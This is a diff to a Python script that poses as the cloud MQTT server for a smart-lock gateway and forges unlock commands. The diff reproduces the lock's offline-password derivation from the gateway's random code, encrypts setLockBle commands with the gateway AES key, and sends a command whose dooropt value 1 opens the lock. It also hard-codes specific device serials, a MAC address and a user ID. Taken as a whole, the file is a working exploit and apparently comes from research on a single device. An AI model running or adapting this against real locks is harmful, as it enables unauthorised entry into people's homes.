@@ -1,6 +1,7 @@
 #!/usr/bin/env python3
 import argparse
 import base64
+import hashlib
 import json
 import os
 import random
@@ -15,42 +16,12 @@ import time
 
 GATEWAY_SN = "2T5C244110330"
 LOCK_SN = "61A2243910501"
+LOCK_MODEL = "B6100"
+LOCK_MAC = "C071AA10039E"
+DEFAULT_USER_ID = "6839a614949c5e2129e1f118"
 CALL_TOPIC = f"/orangeiot/{GATEWAY_SN}/call"
 EVENT_TOPIC = f"/orangeiot/{GATEWAY_SN}/event"
 REPLY_TOPIC = f"/orangeiot/{GATEWAY_SN}/reply"
-
-CAPTURED_QUERY_PARTS_ATTR = {
-    "func": "queryPartsAttr",
-    "msgId": 525447318,
-    "userId": "6839a614949c5e2129e1f118",
-    "wfId": GATEWAY_SN,
-    "params": {
-        "sn": LOCK_SN,
-        "model": "B6100",
-        "mac": "C071AA10039E",
-    },
-    "clientId": "app:6839a614949c5e2129e1f118",
-    "timestamp": "1776555960",
-    "topicName": CALL_TOPIC,
-}
-
-CAPTURED_SET_LOCK_BLE = {
-    "func": "setLockBle",
-    "userId": "6839a614949c5e2129e1f118",
-    "msgId": "1354185607",
-    "wfId": GATEWAY_SN,
-    "versionType": "",
-    "tenant": None,
-    "timestamp": "1776555960",
-    "encrypt": (
-        "D2w4uVJ4wdbuM3lk8TgI3wS50ABXVhPwfs6PytS04lJMk7Gc10jmgcxHEzpJgA9XK6+5nlerzBVGqPjFP7d4"
-        "rMRfX0DqjEjassqkmbwMPtWZQl+hde+SwbBaSegNiVHxDoanet8iG/wqB4h2A4RJuhnJOZVNUO5vSaMed2dHE"
-        "5VK1OKvtYmIxiZmmN7mgnZyxt6092HPrMzN0V1LwsPfJh3snKLQ5pIHx2uw7uWs4/injaXdni6IBFd6eayP"
-        "2UlSi4KXmZoSwu1xFeQcpFEJ1JeqT0vhuSeFfFq2gn2XvMV6EP8Zjh6EfoxvJxEU8nAw"
-    ),
-    "clientId": "app:6839a614949c5e2129e1f118",
-}
-
 
 def gateway_key_from_private(path):
     with open(path, "r", encoding="utf-8") as handle:
@@ -95,8 +66,10 @@ def openssl_aes_128_ecb(data, key, decrypt):
                 pass
 
 
-def decrypt_set_lock_ble(command, gateway_key):
-    ciphertext = base64.b64decode(command["encrypt"], validate=True)
+def decrypt_encreport_payload(text, gateway_key):
+    if not gateway_key:
+        return None
+    ciphertext = bytes.fromhex(text)
     plaintext = openssl_aes_128_ecb(ciphertext, gateway_key, decrypt=True).rstrip(b"\x00\t\r\n ")
     return json.loads(plaintext.decode("utf-8"))
 
@@ -112,59 +85,57 @@ def encrypt_set_lock_ble(inner, gateway_key, target_len=None):
     return base64.b64encode(ciphertext).decode()
 
 
-def describe_set_lock_ble(command, gateway_key):
-    if not gateway_key:
-        return None
-    try:
-        inner = decrypt_set_lock_ble(command, gateway_key)
-    except Exception as exc:
-        return f"decrypt failed: {exc}"
-    params = inner.get("params") if isinstance(inner.get("params"), dict) else {}
-    offline_pwd = params.get("offlinePwd")
-    offline_pwd_summary = f"len={len(str(offline_pwd))}" if offline_pwd is not None else None
-    return (
-        f"inner msgId={inner.get('msgId')} timestamp={inner.get('timestamp')} "
-        f"dooropt={params.get('dooropt')} userNumberId={params.get('userNumberId')} "
-        f"offlinePwd={offline_pwd_summary}"
-    )
+def offline_pwd_from_random_code(gateway_sn, random_code, timestamp):
+    window = int(timestamp) // 20
+    seed = f"{gateway_sn}{random_code}{window}".upper().encode("utf-8")
+    digest = hashlib.sha256(seed).digest()
+    value = digest[3] << 24 | digest[2] << 16 | digest[1] << 8 | digest[0]
+    return f"{value % 1000000:06d}"
 
 
-def load_capture_from_log(path, index):
-    query_payloads = []
-    command_payloads = []
+def make_query_parts_attr(user_id, timestamp, msg_id):
+    return {
+        "func": "queryPartsAttr",
+        "msgId": msg_id,
+        "userId": user_id,
+        "wfId": GATEWAY_SN,
+        "params": {
+            "sn": LOCK_SN,
+            "model": LOCK_MODEL,
+            "mac": LOCK_MAC,
+        },
+        "clientId": f"app:{user_id}",
+        "timestamp": timestamp,
+        "topicName": CALL_TOPIC,
+    }
 
-    with open(path, "r", encoding="utf-8", errors="replace") as handle:
-        for line in handle:
-            if "payload_text:" in line:
-                text = line.split("payload_text:", 1)[1].strip().rstrip("\x00")
-            elif "json:" in line:
-                text = line.split("json:", 1)[1].strip().rstrip("\x00")
-            else:
-                continue
-            if not text.startswith("{"):
-                continue
-            try:
-                data = json.loads(text)
-            except json.JSONDecodeError:
-                continue
-            if data.get("func") == "queryPartsAttr" and "params" in data:
-                query_payloads.append(data)
-            elif data.get("func") == "setLockBle" and data.get("encrypt"):
-                base64.b64decode(data["encrypt"], validate=True)
-                command_payloads.append(data)
 
-    if not command_payloads:
-        raise ValueError(f"no setLockBle command payloads found in {path}")
-
-    command = command_payloads[index]
-    query = query_payloads[-1] if query_payloads else dict(CAPTURED_QUERY_PARTS_ATTR)
-    print(
-        f"loaded capture from {path}: setLockBle index={index} "
-        f"msgId={command.get('msgId')} timestamp={command.get('timestamp')} "
-        f"query_msgId={query.get('msgId')}",
-        flush=True,
-    )
-    return query, command
+def make_set_lock_ble(user_id, timestamp, msg_id, dooropt, user_number_id, offline_pwd, gateway_key):
+    inner = {
+        "msgtype": "request",
+        "msgId": msg_id,
+        "func": "setLockBle",
+        "params": {
+            "dooropt": dooropt,
+            "userNumberId": user_number_id,
+            "offlinePwd": offline_pwd,
+        },
+        "userId": user_id,
+        "wfId": GATEWAY_SN,
+        "esn": LOCK_SN,
+        "timestamp": timestamp,
+    }
+    return {
+        "func": "setLockBle",
+        "userId": user_id,
+        "msgId": str(msg_id),
+        "wfId": GATEWAY_SN,
+        "versionType": "",
+        "tenant": None,
+        "timestamp": timestamp,
+        "encrypt": encrypt_set_lock_ble(inner, gateway_key, target_len=240),
+        "clientId": f"app:{user_id}",
+    }
 
 
 def now():
@@ -327,49 +298,45 @@ def make_event_response(event):
     return response
 
 
-def make_report_random_code():
+def make_report_random_code(event=None):
     return {
         "msgtype": "encryptevent",
         "func": "reportRandomCode",
-        "msgId": random.randint(1, 999999999),
+        "msgId": event.get("msgId") if event else random.randint(1, 999999999),
         "timestamp": str(int(time.time())),
         "result": 1,
         "eventparams": {},
     }
 
 
-def make_replay_payloads(fresh_outer, captured_query, captured_command, gateway_key):
-    query = dict(captured_query)
-    command = dict(captured_command)
+def make_replay_payloads(gateway_key, random_code, user_id, dooropt, user_number_id):
+    if not gateway_key:
+        raise ValueError("gateway key is required to generate setLockBle")
+    if not random_code:
+        raise ValueError("current reportRandomCode.randomCode is required to generate offlinePwd")
 
-    if fresh_outer:
-        timestamp = str(int(time.time()))
-        query_msg_id = random.randint(100000000, 1999999999)
-        command_msg_id = random.randint(100000000, 1999999999)
-        query["timestamp"] = timestamp
-        query["msgId"] = query_msg_id
-        command["timestamp"] = timestamp
-        command["msgId"] = str(command_msg_id)
-
-        if gateway_key:
-            inner = decrypt_set_lock_ble(captured_command, gateway_key)
-            captured_len = len(base64.b64decode(captured_command["encrypt"], validate=True))
-            inner["timestamp"] = timestamp
-            inner["msgId"] = command_msg_id
-            inner["userId"] = command.get("userId", inner.get("userId"))
-            inner["wfId"] = command.get("wfId", inner.get("wfId"))
-            inner["esn"] = LOCK_SN
-            command["encrypt"] = encrypt_set_lock_ble(inner, gateway_key, captured_len)
-        else:
-            print(
-                f"[{now()}] warning: --fresh-outer used without gateway key; keeping old setLockBle encrypt",
-                flush=True,
-            )
-
-    return query, command
+    timestamp = str(int(time.time()))
+    query_msg_id = random.randint(100000000, 1999999999)
+    command_msg_id = random.randint(100000000, 1999999999)
+    offline_pwd = offline_pwd_from_random_code(GATEWAY_SN, random_code, timestamp)
+    query = make_query_parts_attr(user_id, timestamp, query_msg_id)
+    command = make_set_lock_ble(
+        user_id,
+        timestamp,
+        command_msg_id,
+        dooropt,
+        user_number_id,
+        offline_pwd,
+        gateway_key,
+    )
+    summary = (
+        f"inner msgId={command_msg_id} timestamp={timestamp} "
+        f"dooropt={dooropt} userNumberId={user_number_id} offlinePwd=len=6"
+    )
+    return query, command, summary
 
 
-def send_captured_commands(
+def send_generated_commands(
     conn,
     delay,
     skip_query,
@@ -377,22 +344,35 @@ def send_captured_commands(
     query_ok_seen,
     command_reply_seen,
     unlock_event_seen,
-    fresh_outer,
     wait_startup_complete,
     startup_complete_seen,
     send_lock,
-    captured_query,
-    captured_command,
     gateway_key,
+    replay_state,
+    user_id,
+    dooropt,
+    user_number_id,
 ):
-    query, command = make_replay_payloads(fresh_outer, captured_query, captured_command, gateway_key)
-
     time.sleep(delay)
     if wait_startup_complete:
         if startup_complete_seen.wait(timeout=45):
             print(f"[{now()}] observed startup keyListBle c; starting replay", flush=True)
         else:
             print(f"[{now()}] startup completion timeout; starting replay anyway", flush=True)
+
+    random_code = replay_state.get("random_code") if replay_state else None
+    try:
+        query, command, inner_summary = make_replay_payloads(
+            gateway_key,
+            random_code,
+            user_id,
+            dooropt,
+            user_number_id,
+        )
+    except ValueError as exc:
+        print(f"[{now()}] cannot generate replay command: {exc}", flush=True)
+        return
+    print(f"[{now()}] generated fresh offlinePwd from current randomCode", flush=True)
 
     if not skip_query:
         print(
@@ -407,19 +387,11 @@ def send_captured_commands(
                 print(f"[{now()}] queryPartsAttr code=200 timeout; sending command anyway", flush=True)
         else:
             time.sleep(1.0)
-    inner_summary = describe_set_lock_ble(command, gateway_key)
-    if inner_summary:
-        print(
-            f"[{now()}] replay -> gateway setLockBle encrypted "
-            f"outer msgId={command['msgId']} timestamp={command['timestamp']} {inner_summary}",
-            flush=True,
-        )
-    else:
-        print(
-            f"[{now()}] replay -> gateway setLockBle captured encrypt "
-            f"msgId={command['msgId']} timestamp={command['timestamp']}",
-            flush=True,
-        )
+    print(
+        f"[{now()}] replay -> gateway setLockBle encrypted "
+        f"outer msgId={command['msgId']} timestamp={command['timestamp']} {inner_summary}",
+        flush=True,
+    )
     publish(conn, send_lock, CALL_TOPIC, json_payload(command))
     if command_reply_seen.wait(timeout=12):
         if unlock_event_seen.wait(timeout=8):
@@ -440,6 +412,7 @@ def handle_client(raw_conn, addr, context, args):
     unlock_event_seen = threading.Event()
     startup_complete_seen = threading.Event()
     random_code_sent = False
+    replay_state = {"random_code": None}
     send_lock = threading.Lock()
 
     while True:
@@ -465,7 +438,7 @@ def handle_client(raw_conn, addr, context, args):
             if not replay_started and any(topic == CALL_TOPIC for topic, _qos in topics):
                 replay_started = True
                 threading.Thread(
-                    target=send_captured_commands,
+                    target=send_generated_commands,
                     args=(
                         conn,
                         args.delay,
@@ -474,13 +447,14 @@ def handle_client(raw_conn, addr, context, args):
                         query_ok_seen,
                         command_reply_seen,
                         unlock_event_seen,
-                        args.fresh_outer,
                         args.wait_startup_complete,
                         startup_complete_seen,
                         send_lock,
-                        args.captured_query,
-                        args.captured_command,
                         args.gateway_key,
+                        replay_state,
+                        args.user_id,
+                        args.dooropt,
+                        args.user_number_id,
                     ),
                     daemon=True,
                 ).start()
@@ -492,7 +466,24 @@ def handle_client(raw_conn, addr, context, args):
                 send_packet(conn, send_lock, mqtt_packet(4, 0, struct.pack("!H", packet_id)))
             if args.respond_random_code and topic.endswith("/encreport") and not random_code_sent:
                 random_code_sent = True
-                response = make_report_random_code()
+                encreport = None
+                try:
+                    encreport = decrypt_encreport_payload(text, args.gateway_key)
+                except Exception as exc:
+                    print(f"[{now()}] encreport decrypt failed: {exc}", flush=True)
+                if encreport:
+                    eventparams = encreport.get("eventparams")
+                    random_code = eventparams.get("randomCode") if isinstance(eventparams, dict) else None
+                    if isinstance(random_code, str):
+                        replay_state["random_code"] = random_code
+                    random_code_summary = f"len={len(random_code)}" if isinstance(random_code, str) else None
+                    print(
+                        f"[{now()}] encreport decrypted func={encreport.get('func')} "
+                        f"msgId={encreport.get('msgId')} timestamp={encreport.get('timestamp')} "
+                        f"randomCode={random_code_summary}",
+                        flush=True,
+                    )
+                response = make_report_random_code(encreport)
                 print(
                     f"[{now()}] replay -> gateway reportRandomCode msgId={response['msgId']} "
                     f"timestamp={response['timestamp']}",
@@ -559,22 +550,13 @@ def main():
     parser.add_argument("--delay", type=float, default=3.0)
     parser.add_argument("--skip-query", action="store_true")
     parser.add_argument(
-        "--fresh-outer",
-        action="store_true",
-        help="replace outer and decrypted inner msgId/timestamp when --private-wifilist is available",
-    )
-    parser.add_argument(
         "--private-wifilist",
         default="private/cloud-wifilist-sensitive.json",
         help="private cloud wifiList JSON with gateway password1/password2 for setLockBle AES-128-ECB",
     )
-    parser.add_argument("--mitm-log", help="load captured queryPartsAttr/setLockBle payloads from tls_mqtt_probe log")
-    parser.add_argument(
-        "--capture-index",
-        type=int,
-        default=-1,
-        help="setLockBle command index from --mitm-log, Python-style; default -1 means latest",
-    )
+    parser.add_argument("--user-id", default=DEFAULT_USER_ID, help="app/cloud user id to place in generated commands")
+    parser.add_argument("--dooropt", type=int, default=1, help="setLockBle params.dooropt; 1 opens/unlocks")
+    parser.add_argument("--user-number-id", type=int, default=None, help="setLockBle params.userNumberId")
     parser.add_argument("--wait-query-reply", action="store_true", help="wait for queryPartsAttr response before setLockBle")
     parser.add_argument(
         "--wait-startup-complete",
@@ -598,15 +580,11 @@ def main():
     else:
         args.gateway_key = None
         print(f"gateway key unavailable; {args.private_wifilist} not found", flush=True)
-
-    if args.mitm_log:
-        args.captured_query, args.captured_command = load_capture_from_log(args.mitm_log, args.capture_index)
-    else:
-        args.captured_query = CAPTURED_QUERY_PARTS_ATTR
-        args.captured_command = CAPTURED_SET_LOCK_BLE
-    summary = describe_set_lock_ble(args.captured_command, args.gateway_key)
-    if summary:
-        print(f"captured setLockBle decrypt: {summary}", flush=True)
+    print(
+        f"generated command mode userId={args.user_id} dooropt={args.dooropt} "
+        f"userNumberId={args.user_number_id}",
+        flush=True,
+    )
 
     context = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
     context.load_cert_chain(args.cert, args.key)
